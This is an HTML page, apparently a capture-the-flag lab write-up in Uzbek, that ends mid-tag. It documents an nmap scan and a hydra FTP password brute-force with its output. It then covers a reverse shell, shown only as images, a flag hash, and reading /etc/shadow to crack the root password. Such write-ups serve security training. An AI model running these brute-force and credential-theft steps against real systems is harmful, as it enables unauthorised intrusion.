@@ -1,0 +1,711 @@
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"/><title>Lower7_writeup</title><style>
+/* cspell:disable-file */
+/* webkit printing magic: print all background colors */
+html {
+	-webkit-print-color-adjust: exact;
+}
+* {
+	box-sizing: border-box;
+	-webkit-print-color-adjust: exact;
+}
+
+html,
+body {
+	margin: 0;
+	padding: 0;
+}
+@media only screen {
+	body {
+		margin: 2em auto;
+		max-width: 900px;
+		color: rgb(55, 53, 47);
+	}
+}
+
+body {
+	line-height: 1.5;
+	white-space: pre-wrap;
+}
+
+a,
+a.visited {
+	color: inherit;
+	text-decoration: underline;
+}
+
+.pdf-relative-link-path {
+	font-size: 80%;
+	color: #444;
+}
+
+h1,
+h2,
+h3 {
+	letter-spacing: -0.01em;
+	line-height: 1.2;
+	font-weight: 600;
+	margin-bottom: 0;
+}
+
+/* Override strong tags inside headings to maintain consistent weight */
+h1 strong,
+h2 strong,
+h3 strong {
+	font-weight: 600;
+}
+
+.page-title {
+	font-size: 2.5rem;
+	font-weight: 700;
+	margin-top: 0;
+	margin-bottom: 0.75em;
+}
+
+h1 {
+	font-size: 1.875rem;
+	margin-top: 1.875rem;
+}
+
+h2 {
+	font-size: 1.5rem;
+	margin-top: 1.5rem;
+}
+
+h3 {
+	font-size: 1.25rem;
+	margin-top: 1.25rem;
+}
+
+.source {
+	border: 1px solid #ddd;
+	border-radius: 3px;
+	padding: 1.5em;
+	word-break: break-all;
+}
+
+.callout {
+	border-radius: 10px;
+	padding: 1rem;
+}
+
+figure {
+	margin: 1.25em 0;
+	page-break-inside: avoid;
+}
+
+figcaption {
+	opacity: 0.5;
+	font-size: 85%;
+	margin-top: 0.5em;
+}
+
+mark {
+	background-color: transparent;
+}
+
+.indented {
+	padding-left: 1.5em;
+}
+
+hr {
+	background: transparent;
+	display: block;
+	width: 100%;
+	height: 1px;
+	visibility: visible;
+	border: none;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.09);
+}
+
+img {
+	max-width: 100%;
+}
+
+@media only print {
+	img {
+		max-height: 100vh;
+		object-fit: contain;
+	}
+}
+
+@page {
+	margin: 1in;
+}
+
+.collection-content {
+	font-size: 0.875rem;
+}
+
+.collection-content td {
+	white-space: pre-wrap;
+	word-break: break-word;
+}
+
+.column-list {
+	display: flex;
+	gap: 46px;
+}
+
+.column {
+	min-width: 0;
+	overflow: hidden;
+}
+
+.column > *:first-child {
+	margin-top: 0;
+}
+
+.table_of_contents-item {
+	display: block;
+	font-size: 0.875rem;
+	line-height: 1.3;
+	padding: 0.125rem;
+}
+
+.table_of_contents-indent-1 {
+	margin-left: 1.5rem;
+}
+
+.table_of_contents-indent-2 {
+	margin-left: 3rem;
+}
+
+.table_of_contents-indent-3 {
+	margin-left: 4.5rem;
+}
+
+.table_of_contents-link {
+	text-decoration: none;
+	opacity: 0.7;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.18);
+}
+
+table,
+th,
+td {
+	border: 1px solid rgba(55, 53, 47, 0.09);
+	border-collapse: collapse;
+}
+
+table {
+	border-left: none;
+	border-right: none;
+}
+
+th,
+td {
+	font-weight: normal;
+	padding: 0.25em 0.5em;
+	line-height: 1.5;
+	min-height: 1.5em;
+	text-align: left;
+}
+
+th {
+	color: rgba(55, 53, 47, 0.6);
+}
+
+ol,
+ul {
+	margin: 0;
+	margin-block-start: 0.6em;
+	margin-block-end: 0.6em;
+}
+
+li > ol:first-child,
+li > ul:first-child {
+	margin-block-start: 0.6em;
+}
+
+ul > li {
+	list-style: disc;
+}
+
+ul.to-do-list {
+	padding-inline-start: 0;
+}
+
+ul.to-do-list > li {
+	list-style: none;
+}
+
+.to-do-children-checked {
+	text-decoration: line-through;
+	opacity: 0.375;
+}
+
+ul.toggle > li {
+	list-style: none;
+}
+
+ul {
+	padding-inline-start: 1.7em;
+}
+
+ul > li {
+	padding-left: 0.1em;
+}
+
+ol {
+	padding-inline-start: 1.6em;
+}
+
+ol > li {
+	padding-left: 0.2em;
+}
+
+.mono ol {
+	padding-inline-start: 2em;
+}
+
+.mono ol > li {
+	text-indent: -0.4em;
+}
+
+.toggle {
+	padding-inline-start: 0em;
+	list-style-type: none;
+}
+
+/* Indent toggle children */
+.toggle > li > details {
+	padding-left: 1.7em;
+}
+
+.toggle > li > details > summary {
+	margin-left: -1.1em;
+}
+
+.selected-value {
+	display: inline-block;
+	padding: 0 0.5em;
+	background: rgba(206, 205, 202, 0.5);
+	border-radius: 3px;
+	margin-right: 0.5em;
+	margin-top: 0.3em;
+	margin-bottom: 0.3em;
+	white-space: nowrap;
+}
+
+.collection-title {
+	display: inline-block;
+	margin-right: 1em;
+}
+
+.page-description {
+	margin-bottom: 2em;
+}
+
+.simple-table {
+	margin-top: 1em;
+	font-size: 0.875rem;
+	empty-cells: show;
+}
+.simple-table td {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table th {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table-header-color {
+	background: rgb(247, 246, 243);
+	color: black;
+}
+.simple-table-header {
+	font-weight: 500;
+}
+
+time {
+	opacity: 0.5;
+}
+
+.icon {
+	display: inline-flex;
+	align-items: center;
+	justify-content: center;
+	max-width: 1.2em;
+	max-height: 1.2em;
+	text-decoration: none;
+	vertical-align: text-bottom;
+	margin-right: 0.5em;
+}
+
+img.icon {
+	border-radius: 3px;
+}
+
+.callout img.notion-static-icon {
+	width: 1em;
+	height: 1em;
+}
+
+.callout p {
+	margin: 0;
+}
+
+.callout h1,
+.callout h2,
+.callout h3 {
+	margin: 0 0 0.6rem;
+}
+
+.user-icon {
+	width: 1.5em;
+	height: 1.5em;
+	border-radius: 100%;
+	margin-right: 0.5rem;
+}
+
+.user-icon-inner {
+	font-size: 0.8em;
+}
+
+.text-icon {
+	border: 1px solid #000;
+	text-align: center;
+}
+
+.page-cover-image {
+	display: block;
+	object-fit: cover;
+	width: 100%;
+	max-height: 30vh;
+}
+
+.page-header-icon {
+	font-size: 3rem;
+	margin-bottom: 1rem;
+}
+
+.page-header-icon-with-cover {
+	margin-top: -0.72em;
+	margin-left: 0.07em;
+}
+
+.page-header-icon img {
+	border-radius: 3px;
+}
+
+.link-to-page {
+	margin: 1em 0;
+	padding: 0;
+	border: none;
+	font-weight: 500;
+}
+
+p > .user {
+	opacity: 0.5;
+}
+
+td > .user,
+td > time {
+	white-space: nowrap;
+}
+
+input[type="checkbox"] {
+	transform: scale(1.5);
+	margin-right: 0.6em;
+	vertical-align: middle;
+}
+
+p {
+	margin-top: 0.5em;
+	margin-bottom: 0.5em;
+}
+
+.image {
+	border: none;
+	margin: 1.5em 0;
+	padding: 0;
+	border-radius: 0;
+	text-align: center;
+}
+
+.code,
+code {
+	background: rgba(135, 131, 120, 0.15);
+	border-radius: 3px;
+	padding: 0.2em 0.4em;
+	border-radius: 3px;
+	font-size: 85%;
+	tab-size: 2;
+}
+
+code {
+	color: #eb5757;
+}
+
+.code {
+	padding: 1.5em 1em;
+}
+
+.code-wrap {
+	white-space: pre-wrap;
+	word-break: break-all;
+}
+
+.code > code {
+	background: none;
+	padding: 0;
+	font-size: 100%;
+	color: inherit;
+}
+
+blockquote {
+	font-size: 1em;
+	margin: 1em 0;
+	padding-left: 1em;
+	border-left: 3px solid rgb(55, 53, 47);
+}
+
+blockquote.quote-large {
+	font-size: 1.25em;
+}
+
+.bookmark {
+	text-decoration: none;
+	max-height: 8em;
+	padding: 0;
+	display: flex;
+	width: 100%;
+	align-items: stretch;
+}
+
+.bookmark-title {
+	font-size: 0.85em;
+	overflow: hidden;
+	text-overflow: ellipsis;
+	height: 1.75em;
+	white-space: nowrap;
+}
+
+.bookmark-text {
+	display: flex;
+	flex-direction: column;
+}
+
+.bookmark-info {
+	flex: 4 1 180px;
+	padding: 12px 14px 14px;
+	display: flex;
+	flex-direction: column;
+	justify-content: space-between;
+}
+
+.bookmark-image {
+	width: 33%;
+	flex: 1 1 180px;
+	display: block;
+	position: relative;
+	object-fit: cover;
+	border-radius: 1px;
+}
+
+.bookmark-description {
+	color: rgba(55, 53, 47, 0.6);
+	font-size: 0.75em;
+	overflow: hidden;
+	max-height: 4.5em;
+	word-break: break-word;
+}
+
+.bookmark-href {
+	font-size: 0.75em;
+	margin-top: 0.25em;
+}
+
+.sans { font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol"; }
+.code { font-family: "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace; }
+.serif { font-family: Lyon-Text, Georgia, ui-serif, serif; }
+.mono { font-family: iawriter-mono, Nitti, Menlo, Courier, monospace; }
+.pdf .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK JP'; }
+.pdf:lang(zh-CN) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK SC'; }
+.pdf:lang(zh-TW) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK TC'; }
+.pdf:lang(ko-KR) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK KR'; }
+.pdf .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.pdf .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK JP'; }
+.pdf:lang(zh-CN) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK SC'; }
+.pdf:lang(zh-TW) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK TC'; }
+.pdf:lang(ko-KR) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK KR'; }
+.pdf .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.highlight-default {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.highlight-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.highlight-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.highlight-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.highlight-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.highlight-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.highlight-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.highlight-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.highlight-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.highlight-default_background {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray_background {
+	background: rgba(42, 28, 0, 0.07);
+}
+.highlight-brown_background {
+	background: rgba(139, 46, 0, 0.086);
+}
+.highlight-orange_background {
+	background: rgba(224, 101, 1, 0.129);
+}
+.highlight-yellow_background {
+	background: rgba(211, 168, 0, 0.137);
+}
+.highlight-teal_background {
+	background: rgba(0, 100, 45, 0.09);
+}
+.highlight-blue_background {
+	background: rgba(0, 124, 215, 0.094);
+}
+.highlight-purple_background {
+	background: rgba(102, 0, 178, 0.078);
+}
+.highlight-pink_background {
+	background: rgba(197, 0, 93, 0.086);
+}
+.highlight-red_background {
+	background: rgba(223, 22, 0, 0.094);
+}
+.block-color-default {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.block-color-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.block-color-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.block-color-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.block-color-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.block-color-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.block-color-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.block-color-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.block-color-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.block-color-default_background {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray_background {
+	background: rgba(240, 239, 237, 1);
+}
+.block-color-brown_background {
+	background: rgba(245, 237, 233, 1);
+}
+.block-color-orange_background {
+	background: rgba(251, 235, 222, 1);
+}
+.block-color-yellow_background {
+	background: rgba(249, 243, 220, 1);
+}
+.block-color-teal_background {
+	background: rgba(232, 241, 236, 1);
+}
+.block-color-blue_background {
+	background: rgba(229, 242, 252, 1);
+}
+.block-color-purple_background {
+	background: rgba(243, 235, 249, 1);
+}
+.block-color-pink_background {
+	background: rgba(250, 233, 241, 1);
+}
+.block-color-red_background {
+	background: rgba(252, 233, 231, 1);
+}
+.select-value-color-default { background-color: rgba(42, 28, 0, 0.07); }
+.select-value-color-gray { background-color: rgba(28, 19, 1, 0.11); }
+.select-value-color-brown { background-color: rgba(127, 51, 0, 0.156); }
+.select-value-color-orange { background-color: rgba(196, 88, 0, 0.203); }
+.select-value-color-yellow { background-color: rgba(209, 156, 0, 0.282); }
+.select-value-color-green { background-color: rgba(0, 96, 38, 0.156); }
+.select-value-color-blue { background-color: rgba(0, 118, 217, 0.203); }
+.select-value-color-purple { background-color: rgba(92, 0, 163, 0.141); }
+.select-value-color-pink { background-color: rgba(183, 0, 78, 0.152); }
+.select-value-color-red { background-color: rgba(206, 24, 0, 0.164); }
+
+.checkbox {
+	display: inline-flex;
+	vertical-align: text-bottom;
+	width: 16;
+	height: 16;
+	background-size: 16px;
+	margin-left: 2px;
+	margin-right: 5px;
+}
+
+.checkbox-on {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20width%3D%2216%22%20height%3D%2216%22%20fill%3D%22%2358A9D7%22%2F%3E%0A%3Cpath%20d%3D%22M6.71429%2012.2852L14%204.9995L12.7143%203.71436L6.71429%209.71378L3.28571%206.2831L2%207.57092L6.71429%2012.2852Z%22%20fill%3D%22white%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+
+.checkbox-off {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20x%3D%220.75%22%20y%3D%220.75%22%20width%3D%2214.5%22%20height%3D%2214.5%22%20fill%3D%22white%22%20stroke%3D%22%2336352F%22%20stroke-width%3D%221.5%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+	
+</style></head><body><article id="326f9ceb-afc8-8017-bf3f-ec3afe9afef7" class="page sans"><header><h1 class="page-title" dir="auto">Lower7_writeup</h1><p class="page-description" dir="auto"></p></header><div class="page-body"><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-802d-93df-ca2757f4c4f2" class="">✍️Author: Shahobiddin Xudoyberdiyev (Ghostlayer)<br/>📅Data:  17.03.2026</p></div><div style="display:contents" dir="auto"><hr id="326f9ceb-afc8-80e3-96ba-da55de6c1267"/></div><div style="display:contents" dir="ltr"><figure class="block-color-default_background callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-8000-adb1-f03293075e85"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-805e-90ef-f49326b2395f" class=""><code>IP address:</code> 10.13.1.195</p></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80fe-b3a5-eb5b04702638" class=""><code>OS:</code> Linux</p></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80f1-93b5-c863eb29ff06" class=""><code>Users:</code> a.clark</p></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8006-b2ae-c65e772626f1" class=""><code>Ports:</code> 21, 3000</p></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8087-b9ec-fb6d04e488d0" class=""><code>Vulnerabilities:</code> </p></div><div style="display:contents" dir="auto"><ul id="326f9ceb-afc8-80c9-8674-de586f8378a2" class="bulleted-list"><li style="list-style-type:disc"> ftp orqali ulanganda fayl yuklashga ruxsat mavjud.</li></ul></div><div style="display:contents" dir="auto"><ul id="326f9ceb-afc8-806d-b5c9-ca946e54f1ce" class="bulleted-list"><li style="list-style-type:disc">a.clark user uchun /etc/shadow faylini o’qishga ruxsat berilgan</li></ul></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8003-978e-dc18377d8dac" class="">
+</p></div></div></figure></div><div style="display:contents" dir="auto"><h3 id="326f9ceb-afc8-8091-ac76-e6d96178c90d" class="">Target:</h3></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-809e-bd30-e666e429426f" class="image"><a href="Lower7_writeup/image.png"><img style="width:703.9750366210938px" src="Lower7_writeup/image.png"/></a></figure></div><div style="display:contents" dir="auto"><h3 id="326f9ceb-afc8-80cc-9713-d7bf2aee7330" class="">Enumeration: <code>nmap scan</code></h3></div><div style="display:contents" dir="ltr"><figure class="callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-80f9-9b96-ca6bd50b54d6"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="326f9ceb-afc8-804b-89fc-dca5b16a7240" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">nmap -sSVC -Pn -p- --min-rate 5000 10.13.1.195 -T4</code></pre></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80af-b53d-dd35959db270" class="">Starting Nmap 7.95 ( <a href="https://nmap.org/">https://nmap.org</a> ) at 2026-03-17 02:55 EDT<br/>Nmap scan report for 10.13.1.195<br/>Host is up (0.0023s latency).<br/>Not shown: 65533 closed tcp ports (reset)<br/>PORT     STATE SERVICE VERSION<br/><mark class="highlight-red">21/tcp   open  ftp     vsftpd 2.0.8 or later</mark><br/><mark class="highlight-red">3000/tcp open  http    Node.js (Express middleware)</mark><br/>|_http-title: Site doesn&#x27;t have a title (text/html; charset=utf-8).<br/>MAC Address: 08:00:27:96:10:DC (PCS Systemtechnik/Oracle VirtualBox virtual NIC)</p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80cb-ab4f-d0e07d573c28" class="image"><a href="Lower7_writeup/image%201.png"><img style="width:630.3875122070312px" src="Lower7_writeup/image%201.png"/></a></figure></div></div></figure></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-808a-9aa7-d945dbb7bb67" class="">21 port ochiq bo’lganligi uchun <mark class="highlight-red">root:root</mark> credentiali bilan kirishga urinib ko’ramiz:</p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-804d-856c-eb0fda49b436" class="image"><a href="Lower7_writeup/image%202.png"><img style="width:703.9500122070312px" src="Lower7_writeup/image%202.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80e8-9a84-feac75ab569d" class=""><mark class="highlight-red">root:root</mark> credential bilan kirib bo’lmadi, lekin qimmatli ma’lumotga duch keldik, tizimdagi mavjud user topildi: <code>a.clark.</code> Endi crack qilamiz.</p></div><div style="display:contents" dir="auto"><h3 id="326f9ceb-afc8-80a0-9d7d-d254f0cceb27" class=""><code>crack:</code></h3></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80c8-bbd5-c275d73d1912" class="">Parolini aniqladik: <code>dragon</code></p></div><div style="display:contents" dir="ltr"><figure class="block-color-default_background callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-80c7-aa5c-c8dc2c7520cf"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8047-a835-dbb7ee7bf5ef" class="">┌──(kali㉿ghost)-[~]<br/>└─$ <mark class="highlight-red">hydra -l a.clark -P /usr/share/wordlists/rockyou.txt </mark><mark class="highlight-red"><a href="ftp://10.13.1.195/">ftp://10.13.1.195</a></mark><mark class="highlight-red"> -V</mark><br/>Hydra v9.5 (c) 2023 by van Hauser/THC &amp; David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).<br/>…<br/>[ATTEMPT] target 10.13.1.195 - login &quot;a.clark&quot; - pass &quot;taylor&quot; - 95 of 14344399 [child 8] (0/0)<br/>[ATTEMPT] target 10.13.1.195 - login &quot;a.clark&quot; - pass &quot;yellow&quot; - 96 of 14344399 [child 14] (0/0)<br/><mark class="highlight-red">[21][ftp] host: 10.13.1.195   login: a.clark   password: dragon</mark><br/>1 of 1 target successfully completed, 1 valid password found<br/>Hydra (<a href="https://github.com/vanhauser-thc/thc-hydra">https://github.com/vanhauser-thc/thc-hydra</a>) finished at 2026-03-17 03:26:54<br/></p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80bf-879c-d919aed608b3" class="image"><a href="Lower7_writeup/image%203.png"><img style="width:630.2875366210938px" src="Lower7_writeup/image%203.png"/></a></figure></div></div></figure></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8067-abd4-cbf9cb41485e" class="">ftp orqali a.clarkuseriga ulandik: </p></div><div style="display:contents" dir="ltr"><figure class="block-color-default_background callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-80ab-8286-d6b6468bf8ef"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80ee-a40d-daacff4fc134" class="">Connected to 10.13.1.195.<br/>220 &quot;Hello a.clark, Welcome to your FTP server.&quot;<br/>Name (10.13.1.195:kali): <mark class="highlight-red">a.clark</mark><br/>331 Please specify the password.<br/>Password:<br/><mark class="highlight-red">230 Login successful.<br/></mark>Remote system type is UNIX.<br/>Using binary mode to transfer files.<br/>ftp&gt;</p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-800b-9497-e119d344e2e3" class="image"><a href="Lower7_writeup/image%204.png"><img style="width:630.3500366210938px" src="Lower7_writeup/image%204.png"/></a></figure></div></div></figure></div><div style="display:contents" dir="auto"><h3 id="326f9ceb-afc8-8027-8558-e0be5394d80a" class=""><mark class="highlight-red"><code>reverse shell:</code></mark><mark class="highlight-red"> </mark></h3></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80a3-b8ec-cd73b3ba21ac" class="image"><a href="Lower7_writeup/image%205.png"><img style="width:703.9874877929688px" src="Lower7_writeup/image%205.png"/></a></figure></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-803a-b8ea-d7ccdcaf629d" class="image"><a href="Lower7_writeup/image%206.png"><img style="width:703.9500122070312px" src="Lower7_writeup/image%206.png"/></a></figure></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-809c-827a-fbf025693a13" class="image"><a href="Lower7_writeup/image%207.png"><img style="width:703.9750366210938px" src="Lower7_writeup/image%207.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-80df-a7a4-ff8360987299" class="">reverse shell oldik hamda shellni upgrade qildik.</p></div><div style="display:contents" dir="auto"><h2 id="326f9ceb-afc8-80de-ba17-e87b1081857b" class=""><code>user flag:</code> </h2></div><div style="display:contents" dir="ltr"><figure class="block-color-default_background callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-804a-b33d-d3e83fafe1ff"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="326f9ceb-afc8-806f-b3a8-fb1c733b5d87" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">9f903b45d270a2d0b95c68b4f3aac03f</code></pre></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-809a-b234-d00bc44b7c74" class="image"><a href="Lower7_writeup/image%208.png"><img style="width:630.3875122070312px" src="Lower7_writeup/image%208.png"/></a></figure></div></div></figure></div><div style="display:contents" dir="auto"><h3 id="326f9ceb-afc8-8021-8a23-df2f64efa748" class=""><mark class="highlight-red">privilege escalation:</mark></h3></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-804a-a4fe-cc4206f5dd64" class="">a.clark userida /etc/shadow faylini o’qishga ruxsati borligini ko’rmoqdamiz, o’qib root userning hashini olamiz va crack qilamiz:</p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80ac-8c90-d60ba09c3898" class="image"><a href="Lower7_writeup/image%209.png"><img style="width:703.9625244140625px" src="Lower7_writeup/image%209.png"/></a></figure></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80fe-8068-fb69fb5d5fe9" class="image"><a 